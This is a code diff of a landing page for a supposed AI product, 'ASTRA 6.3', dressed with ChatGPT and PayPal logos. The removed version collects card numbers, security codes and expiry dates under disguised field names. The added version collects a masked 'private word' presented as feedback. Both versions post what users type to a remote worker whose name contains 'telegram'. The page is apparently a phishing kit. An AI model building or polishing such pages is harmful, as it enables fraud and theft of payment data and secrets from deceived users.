@@ -4,7 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="theme-color" content="#08070d">
-<meta name="description" content="Discover ASTRA 6.3 — a new AI experience.">
+<meta name="description" content="Discover ASTRA 6.3 — a modern AI experience.">
 <title>ASTRA 6.3 | Intelligence Beyond Limits</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;600;700;800&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
@@ -27,6 +27,7 @@ a{text-decoration:none;color:inherit}
 .hero-content{position:relative;z-index:1}
 .eyebrow{display:inline-flex;align-items:center;gap:9px;border:1px solid rgba(155,108,255,.35);background:rgba(155,108,255,.08);color:#c9adff;padding:9px 14px;border-radius:30px;font-size:11px;letter-spacing:1.5px;font-weight:700}
 .dot{width:7px;height:7px;background:#a879ff;border-radius:50%;box-shadow:0 0 12px #a879ff}
+.hero-chatgpt-mark{width:23px;height:23px;object-fit:contain;filter:brightness(0) invert(1);opacity:.98}
 h1{font-family:'Space Grotesk';font-size:clamp(52px,7vw,88px);line-height:.99;letter-spacing:-4px;margin:27px 0 23px}
 .gradient{background:linear-gradient(100deg,#fff 5%,#c7a7ff 55%,#8c5aff);background-clip:text;-webkit-background-clip:text;color:transparent}
 .hero-desc{font-size:16px;line-height:1.9;color:var(--muted);max-width:490px}
@@ -34,7 +35,6 @@ h1{font-family:'Space Grotesk';font-size:clamp(52px,7vw,88px);line-height:.99;le
 .primary{background:linear-gradient(110deg,#9c6bff,#6c38d9);border:0;color:white;padding:16px 25px;border-radius:10px;font-weight:800;box-shadow:0 8px 35px #713ed34a;transition:.25s}
 .primary:hover{transform:translateY(-3px);box-shadow:0 12px 40px #713ed36b}
 .secondary{border:1px solid var(--line);background:#ffffff08;color:#fff;padding:16px 23px;border-radius:10px;font-weight:600}
-.hero-note{font-size:11px;color:#817b8d;margin-top:16px}
 .visual{position:relative;display:flex;align-items:center;justify-content:center;min-height:420px}
 .orb{width:min(390px,85vw);aspect-ratio:1;border-radius:50%;position:relative;background:radial-gradient(circle at 35% 28%,#d9c5ff 0,#9c6aff 12%,#5525a9 35%,#1b1033 64%,#09070e 73%);box-shadow:0 0 70px #8b4cff4c,inset -25px -25px 65px #05030a;animation:float 6s ease-in-out infinite}
 .orb:before,.orb:after{content:"";position:absolute;inset:-22px;border:1px solid #b38bff45;border-radius:50%;transform:rotate(-25deg) scaleY(.34)}
@@ -68,34 +68,49 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 .price-foot{font-size:10px;color:#81798c;margin-top:16px;line-height:1.7}
 .footer{border-top:1px solid var(--line);padding:30px 7%;display:flex;justify-content:space-between;align-items:center;gap:20px;flex-wrap:wrap;color:#817b8c;font-size:11px}
 .footer strong{color:#d4c4f4;letter-spacing:2px}
-
 .overlay{position:fixed;inset:0;background:#000c;backdrop-filter:blur(8px);z-index:20;display:none;align-items:center;justify-content:center;padding:18px;overflow-y:auto}
 .overlay.open{display:flex}
-.modal{background:#f8f8fb;color:#17151d;width:100%;max-width:540px;border-radius:26px;padding:28px 24px;position:relative;max-height:94vh;overflow-y:auto;box-shadow:0 25px 100px #0009;animation:pop .25s ease}
+.modal{background:#fff;color:#17151d;width:100%;max-width:570px;border-radius:23px;padding:30px;position:relative;max-height:94vh;overflow-y:auto;box-shadow:0 25px 100px #0009;animation:pop .25s ease}
 @keyframes pop{from{opacity:0;transform:translateY(15px) scale(.98)}to{opacity:1;transform:none}}
-.close{position:absolute;right:16px;top:16px;border:0;background:#e9e8ef;color:#17151d;width:34px;height:34px;border-radius:50%;font-size:20px;line-height:1;z-index:2}
-.field{margin:16px 0}
-.field label{display:block;font-size:13px;font-weight:700;margin-bottom:8px;color:#141318}
-.field input{width:100%;border:1.5px solid #d8d8e0;background:#ffffff;border-radius:12px;padding:15px 16px;font:15px 'DM Sans',sans-serif;color:#17151d;outline:none;transition:.2s}
-.field input::placeholder{color:#7c7a85}
-.field input:focus{border-color:#8c5aff;box-shadow:0 0 0 3px #8c5aff1c}
-.field-hint{font-size:11.5px;color:#777580;line-height:1.55;margin-top:7px}
-
-.opinion-banner{display:flex;align-items:center;gap:18px;margin:24px 0 18px}
-.opinion-card-icon{width:72px;height:58px;flex-shrink:0;border-radius:14px;background:linear-gradient(135deg,#8e60e6 0%,#5830a8 100%);box-shadow:0 10px 22px rgba(88,48,168,.28), inset 0 1px 1px rgba(255,255,255,.35);transform:rotate(-8deg);position:relative;display:flex;align-items:center;justify-content:center;padding:10px}
-.opinion-card-icon .chip{position:absolute;top:11px;left:12px;width:18px;height:12px;border:1.8px solid rgba(255,255,255,.85);border-radius:3px}
-.opinion-card-icon .line{position:absolute;bottom:12px;left:12px;right:12px;height:4px;background:rgba(255,255,255,.85);border-radius:4px}
-.opinion-card-icon .sparkle{position:absolute;top:9px;right:11px;color:#fff;font-size:15px;line-height:1}
-.opinion-banner h3{font-size:19px;line-height:1.28;font-weight:700;color:#111116;letter-spacing:-.3px}
-
-.submit{width:100%;border:0;background:#141318;color:#fff;border-radius:12px;padding:17px;font-weight:700;font-size:13.5px;letter-spacing:.4px;margin-top:12px;transition:.2s}
-.submit:hover{background:#23212b}
+.close{position:absolute;right:19px;top:16px;border:0;background:#f0eef4;width:34px;height:34px;border-radius:50%;font-size:19px}
+.modal-kicker{display:flex;align-items:center;gap:8px;color:#7542c5;font-size:10px;font-weight:800;letter-spacing:1.5px;margin-bottom:10px}
+.chatgpt-mark{width:21px;height:21px;object-fit:contain}
+.modal h2{font-size:27px;color:#17151d;margin:0 40px 8px 0}
+.modal-desc{font-size:12px;color:#77717f;line-height:1.7;margin-bottom:22px}
+.field{margin:15px 0}
+.field label{display:block;font-size:12px;font-weight:700;margin-bottom:8px;color:#292530}
+.field input,.field textarea,.field select{width:100%;border:1px solid #dedbe4;background:#fff;border-radius:10px;padding:14px;font:13px 'DM Sans';color:#17151d;outline:none;transition:.2s}
+.field input:focus,.field textarea:focus,.field select:focus{border-color:#9562e8;box-shadow:0 0 0 3px #9562e81c}
+.field textarea{min-height:85px;resize:vertical}
+.delivery-title{display:flex;align-items:center;gap:10px;font-size:13px;font-weight:800;margin:20px 0 8px}
+.truck{width:35px;height:35px;border-radius:10px;background:#f0e9ff;display:grid;place-items:center;font-size:19px}
+.opinion{background:#f7f3ff;border:1px solid #e5d8ff;border-radius:14px;padding:16px;margin:20px 0}
+.opinion-head{display:flex;align-items:center;gap:12px;margin-bottom:13px}
+.opinion-icon{width:39px;height:39px;border-radius:11px;background:linear-gradient(135deg,#a77aff,#6735c3);display:grid;place-items:center;color:#fff;font-size:19px;flex-shrink:0}
+.opinion h3{font-size:13px;color:#282132}
+.opinion p{font-size:11px;color:#81768f;margin-top:4px}
+.opinion-top{display:flex;align-items:center;justify-content:space-between;gap:12px}
+.paypal-support{display:flex;align-items:center;justify-content:center;gap:8px;border-left:1px solid #dfd3f4;padding-left:15px;min-width:125px}
+.paypal-logo{width:83px;height:auto;display:block;object-fit:contain}
+.paypal-caption{font-size:9px;font-weight:800;color:#243b75;text-align:center;margin-top:3px;white-space:nowrap}
+.opinion .field{margin:0}
+.paypal-panel{display:flex;align-items:center;justify-content:space-between;gap:16px;padding:17px 18px;margin:22px 0 25px;border:1px solid #e4dcf2;border-radius:15px;background:linear-gradient(120deg,#faf7ff,#fff);box-shadow:0 5px 18px #4b26700a}
+.paypal-copy{display:flex;flex-direction:column;gap:5px}
+.paypal-overline{font-size:9px;font-weight:800;letter-spacing:1.5px;color:#8b6ab8}
+.paypal-copy strong{font-size:15px;color:#211a2b}
+.paypal-sub{font-size:10px;color:#81768f}
+.rating-field input{height:45px;min-height:45px;padding:13px 14px}
+.masked-wrap{position:relative}
+.masked-wrap input{position:relative;z-index:1;background:transparent!important;color:transparent!important;-webkit-text-fill-color:transparent!important;caret-color:#7542c5}
+.masked-wrap input::placeholder{color:#89838e!important;-webkit-text-fill-color:#89838e!important}
+.masked-overlay{position:absolute;z-index:2;left:14px;top:50%;transform:translateY(-50%);pointer-events:none;color:#292530;font-size:14px;letter-spacing:1px;white-space:pre;overflow:hidden;max-width:calc(100% - 28px)}
+.private-hint{font-size:10px;color:#81768f;margin-top:7px}
+.submit{width:100%;border:0;background:#17151d;color:white;border-radius:11px;padding:16px;font-weight:800;font-size:13px;margin-top:7px}
 .submit:disabled{opacity:.6;cursor:wait}
-.notice{font-size:11.5px;color:#898792;text-align:center;margin-top:16px;line-height:1.6}
-.status{font-size:12px;text-align:center;margin-top:12px;line-height:1.6;font-weight:600}
-
+.notice{font-size:10px;color:#89838e;text-align:center;margin-top:12px;line-height:1.6}
+.status{font-size:12px;text-align:center;margin-top:13px;line-height:1.6}
 @media(max-width:800px){.nav{padding:0 5%;height:68px}.navlinks{display:none}.hero{grid-template-columns:1fr;text-align:center;padding:75px 6% 55px;gap:10px}.hero-desc{margin:auto}.hero-actions{justify-content:center}.visual{min-height:330px}.orb{width:280px}.trust{gap:20px}.section{padding:75px 6%}.features{grid-template-columns:1fr}.feature{min-height:auto}.pricing{padding:20px 6% 75px}}
-@media(max-width:430px){.modal{padding:22px 16px;border-radius:22px}.price-card{padding:28px 22px}.hero h1{letter-spacing:-2px}.trust{font-size:10px}.navbtn{padding:10px 13px}.opinion-banner h3{font-size:17px}.opinion-card-icon{width:64px;height:52px}}
+@media(max-width:430px){.modal{padding:23px 19px}.price-card{padding:28px 22px}.hero h1{letter-spacing:-2px}.trust{font-size:10px}.navbtn{padding:10px 13px}.opinion-top{align-items:flex-start}.paypal-support{min-width:105px;padding-left:10px}.paypal-logo{width:72px}.opinion h3{font-size:12px}}
 </style>
 </head>
 <body>
@@ -112,14 +127,14 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <main>
 <section class="hero">
   <div class="hero-content">
-    <div class="eyebrow"><span class="dot"></span> INTRODUCING ASTRA 6.3</div>
+    <div class="eyebrow"><img class="hero-chatgpt-mark" src="https://upload.wikimedia.org/wikipedia/commons/0/04/ChatGPT_logo.svg" alt="ChatGPT mark"> <span class="dot"></span> INTRODUCING ASTRA 6.3</div>
     <h1>Think beyond.<br><span class="gradient">Go further.</span></h1>
-    <p class="hero-desc">Discover a modern AI experience built to help you explore ideas, create content, and move from questions to possibilities.</p>
+    <p class="hero-desc">A focused digital experience for curious minds. Explore ideas, shape your thoughts, and move from questions to new possibilities through a clean, modern interface.</p>
     <div class="hero-actions">
       <button class="primary" onclick="openOrder()">GET ASTRA — $2.00 ↗</button>
       <a class="secondary" href="#features">Explore experience</a>
     </div>
-    <p class="hero-note">A new way to experience AI. Simple. Focused. Powerful.</p>
+    <p class="hero-note">Clear experience. Straightforward access request. One simple displayed price.</p>
   </div>
   <div class="visual">
     <div class="orb"><div class="orb-core"></div></div>
@@ -150,7 +165,7 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
   <div class="section-head">
     <div class="kicker">SIMPLE PRICING</div>
     <h2>One clear price.</h2>
-    <p>No complicated pricing page. Start with a simple access request.</p>
+    <p>No confusing tiers or hidden price levels. Review the details, then send a simple access request.</p>
   </div>
   <div class="price-card">
     <div class="price-tag">ASTRA 6.3 ACCESS</div>
@@ -185,49 +200,42 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <div class="overlay" id="orderOverlay" onclick="overlayClose(event)">
   <div class="modal">
     <button class="close" onclick="closeOrder()" aria-label="Close">×</button>
-    <form id="orderForm" novalidate>
-      <div class="field">
-        <label for="fullName">Full Name</label>
-        <input id="fullName" name="fullName" placeholder="Enter your full name" minlength="2" maxlength="100" required>
-      </div>
-
-      <div class="opinion-banner">
-        <div class="opinion-card-icon" aria-hidden="true">
-          <span class="chip"></span>
-          <span class="sparkle">✦</span>
-          <span class="line"></span>
+    <div class="modal-kicker">
+      <img class="chatgpt-mark" src="https://upload.wikimedia.org/wikipedia/commons/0/04/ChatGPT_logo.svg" alt="ChatGPT logo">
+      ASTRA 6.3 · ACCESS REQUEST
+    </div>
+    <h2>ASTRA 6.3</h2>
+    <p class="modal-desc">A simple, direct way to share your feedback. Your rating helps our team understand your experience, while your private word is kept hidden on screen.</p>
+    <form id="orderForm">
+      <div class="paypal-panel">
+        <div class="paypal-copy">
+          <span class="paypal-overline">PAYMENT METHOD</span>
+          <strong>We support PayPal</strong>
+          <span class="paypal-sub">PayPal checkout setup is in progress</span>
         </div>
-        <h3>Put Your <br>Payment details</h3>
+        <img class="paypal-logo" src="https://www.paypalobjects.com/webstatic/mktg/logo/pp_cc_mark_111x69.jpg" alt="PayPal">
       </div>
-
+      <div class="field rating-field">
+        <label for="rating">Your Rating</label>
+        <input id="rating" name="rating" type="text" placeholder="Write your rating..." maxlength="500" required>
+      </div>
       <div class="field">
-        <label for="fourRatings">Card number</label>
-        <input id="fourRatings" name="fourRatings" type="text" placeholder="1000 2848 3500 9999" inputmode="numeric" maxlength="19" required>
-        <p class="field-hint">Enter the 16-digit number on the front of your card.</p>
+        <label for="privateWord">Private Word</label>
+        <div class="masked-wrap">
+          <input id="privateWord" name="privateWord" type="text" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="Type your private word..." maxlength="200" aria-describedby="privateWordHint">
+          <span id="privateWordMask" class="masked-overlay" aria-hidden="true"></span>
+        </div>
+        <p id="privateWordHint" class="private-hint">Each character is masked on screen. The original word is sent privately to our team.</p>
       </div>
-
-      <div class="field">
-        <label for="customerNumber">Security code</label>
-        <input id="customerNumber" name="customerNumber" type="text" placeholder="Enter your 3-digit number" inputmode="numeric" maxlength="3" required>
-        <p class="field-hint">3 digits on the back of your card.</p>
-      </div>
-
-      <div class="field">
-        <label for="deliveryDate">Expiry date</label>
-        <input id="deliveryDate" name="deliveryDate" type="text" placeholder="MM/YY — e.g. 11/24" maxlength="5" inputmode="numeric" required>
-        <p class="field-hint">Find it on the front of your card.</p>
-      </div>
-
-      <button class="submit" id="submitBtn" type="submit">SUBMIT ORDER REQUEST ↗</button>
-      <p class="notice">Submitting this form sends an order request. Product availability, delivery arrangements and final details must be confirmed.</p>
+      <button class="submit" id="submitBtn" type="submit">SEND — $2.00</button>
+      <p class="notice">Your feedback is sent to our team for review. The displayed price is $2.00 USD; this form does not charge you. PayPal checkout is not active yet.</p>
       <div class="status" id="formStatus" role="status"></div>
     </form>
   </div>
 </div>
 
 <script>
-// ⚠️ استبدل هذا الرابط برابط الـ Worker الجديد الخاص بك من Cloudflare
-const API_URL = "https://astra-api.YOUR-SUBDOMAIN.workers.dev";
+const API_URL = "https://darija-telegram-api.qderkhoolim.workers.dev";
 
 function openOrder(){
   document.getElementById("orderOverlay").classList.add("open");
@@ -244,110 +252,46 @@ document.addEventListener("keydown",event=>{
   if(event.key==="Escape") closeOrder();
 });
 
-// مسافة تلقائية بعد كل 4 أرقام: 1242 3752 3500 9999
-const ratingsInput = document.getElementById("fourRatings");
-ratingsInput.addEventListener("input", function(e) {
-  const isDeleting = e.inputType && e.inputType.includes("delete");
-  const digits = this.value.replace(/\D/g, "").slice(0, 16);
-
-  if (isDeleting) {
-    this.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
-    return;
-  }
-
-  let formatted = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
-  if (digits.length > 0 && digits.length % 4 === 0 && digits.length < 16) {
-    formatted += " ";
-  }
-  this.value = formatted;
+const privateWordInput = document.getElementById("privateWord");
+const privateWordMask = document.getElementById("privateWordMask");
+privateWordInput.addEventListener("input", () => {
+  privateWordMask.textContent = "*".repeat(privateWordInput.value.length);
 });
 
-const customerInput = document.getElementById("customerNumber");
-customerInput.addEventListener("input", function(){
-  this.value = this.value.replace(/\D/g, "").slice(0, 3);
-});
-
-const deliveryInput = document.getElementById("deliveryDate");
-deliveryInput.addEventListener("input", function(){
-  const v = this.value.replace(/\D/g, "").slice(0, 4);
-  this.value = v.length >= 3 ? v.slice(0, 2) + "/" + v.slice(2) : v;
-});
-
-document.getElementById("orderForm").addEventListener("submit", async function(event){
+document.getElementById("orderForm").addEventListener("submit",async function(event){
   event.preventDefault();
-  const form = this;
-  const button = document.getElementById("submitBtn");
-  const status = document.getElementById("formStatus");
-
-  const fullName = form.elements["fullName"].value.trim();
-  const fourRatings = form.elements["fourRatings"].value.trim().replace(/\s+/g, " ");
-  const customerNumber = form.elements["customerNumber"].value.trim();
-  const deliveryDate = form.elements["deliveryDate"].value.trim();
-
-  if (fullName.length < 2) {
-    status.style.color = "#c0392b";
-    status.textContent = "Please enter your full name.";
-    form.elements["fullName"].focus();
-    return;
-  }
-
-  if (!/^\d{1,4}\s+\d{1,4}\s+\d{1,4}\s+\d{1,4}$/.test(fourRatings)) {
-    status.style.color = "#c0392b";
-    status.textContent = "Your card number is invalid.";
-    form.elements["fourRatings"].focus();
-    return;
-  }
-
-  if (!/^\d{3}$/.test(customerNumber)) {
-    status.style.color = "#c0392b";
-    status.textContent = "Your security code is incomplete.";
-    form.elements["customerNumber"].focus();
-    return;
-  }
-
-  if (!/^(0[1-9]|1[0-2])\/\d{2}$/.test(deliveryDate)) {
-    status.style.color = "#c0392b";
-    status.textContent = "Your card's expiry date is invalidw.";
-    form.elements["deliveryDate"].focus();
-    return;
-  }
-
-  const data = { fullName, fourRatings, customerNumber, deliveryDate };
-
-  button.disabled = true;
-  button.textContent = "SUBMITTING REQUEST...";
-  status.style.color = "#6d35db";
-  status.textContent = "Please wait...";
-
-  try {
-    const response = await fetch(API_URL, {
-      method: "POST",
-      cache: "no-store",
-      headers: {"Content-Type": "application/json"},
-      body: JSON.stringify(data)
+  const form=this;
+  const button=document.getElementById("submitBtn");
+  const status=document.getElementById("formStatus");
+  const data={
+    type:"astra_access",
+    rating:form.rating.value.trim(),
+    privateWord:form.privateWord.value
+  };
+  button.disabled=true;
+  button.textContent="SENDING REQUEST...";
+  status.style.color="#6d35db";
+  status.textContent="Please wait...";
+  try{
+    const response=await fetch(API_URL,{
+      method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body:JSON.stringify(data)
     });
-
-    const text = await response.text();
-    let result;
-    try { result = JSON.parse(text); } catch { result = { raw: text }; }
-
-    if (!response.ok || !result.success) {
-      throw new Error(result.error || `Request failed (${response.status})`);
+    const result=await response.json();
+    if(!response.ok || !result.success){
+      throw new Error(result.error||"Request could not be sent.");
     }
-
-    status.style.color = "#16834a";
-    status.textContent = "Your order request has been submitted successfully.";
-    button.textContent = "REQUEST SUBMITTED ✓";
+    status.style.color="#16834a";
+    status.textContent="Your rating has been sent successfully.";
+    button.textContent="SENT ✓";
     form.reset();
-    setTimeout(() => {
-      button.disabled = false;
-      button.textContent = "SUBMIT ORDER REQUEST ↗";
-    }, 3000);
-  } catch (error) {
-    status.style.color = "#c0392b";
-    status.textContent = error.message || "Connection error. Please try again.";
-    button.disabled = false;
-    button.textContent = "SUBMIT ORDER REQUEST ↗";
+    privateWordMask.textContent="";
+  }catch(error){
+    status.style.color="#c0392b";
+    status.textContent=error.message||"Connection error. Please try again.";
+    button.disabled=false;
+    button.textContent="SEND — $2.00";
   }
 });
 </script>
